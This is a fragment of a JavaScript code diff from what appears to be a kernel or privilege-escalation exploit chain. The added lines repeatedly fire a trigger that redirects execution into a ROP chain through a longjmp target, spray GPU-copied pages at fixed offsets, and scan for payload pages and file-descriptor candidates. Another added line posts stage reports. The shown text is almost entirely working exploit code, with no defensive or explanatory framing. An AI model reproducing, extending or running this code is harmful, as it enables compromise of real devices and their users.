+    if (p12fdRetryStage === 2) {
+      p12_setup_gpu_copy(p12v_va + 0x1f0000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12fdAll[124] = p12fdScan();
+    }
+    if (p12fdRetryStage === 2) {
+      p12_setup_gpu_copy(p12v_va + 0x1f4000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12fdAll[125] = p12fdScan();
+    }
+    if (p12fdRetryStage === 2) {
+      p12_setup_gpu_copy(p12v_va + 0x1f8000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12fdAll[126] = p12fdScan();
+    }
+    if (p12fdRetryStage === 2) {
+      p12_setup_gpu_copy(p12v_va + 0x1fc000, 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12fdAll[127] = p12fdScan();
+    }
+    if (p12fdRetryStage === 2) probePost('p12fd-retry2-scan', 'payPages=' + p12fdPayCount());
+    if (p12fdRetryStage > 0) p12WaitNs = P12_WAIT_NS;
     const p12fdPgSum = p12fdAll.map((s, i) => `p${i}=${s.pays}/${s.ptrs}/${s.nz.toString(16)}/${s.qoff8.toString(16)}`).join(',');
     const p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
       filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
@@ -3150,11 +4535,11 @@ return;
     const p12fdCandsAll = [];
     for (let ei = 0; ei < p12fdTestCount; ei++) {
       const e = p12fdEntries[ei];
-      for (let k = 0; k <= 6; k++) {
+      for (let k = 0; k <= p12fdMaxK; k++) {
         const num = k * 0x4000 + e.s.sampleOff - 8;
         if (num >= 0 && num % 0x30 === 0) {
           const fd = Math.floor(num / 0x30);
-          if (fd >= 0 && fd <= 0x83c) p12fdCandsAll.push({ ei, k, fd, res: RESULT_OFF + 0x100 + p12fdCandsAll.length * 8 });
+          if (fd >= 0 && fd <= p12fdMaxFd) p12fdCandsAll.push({ ei, k, fd, res: RESULT_OFF + 0x100 + p12fdCandsAll.length * 8 });
         }
       }
     }
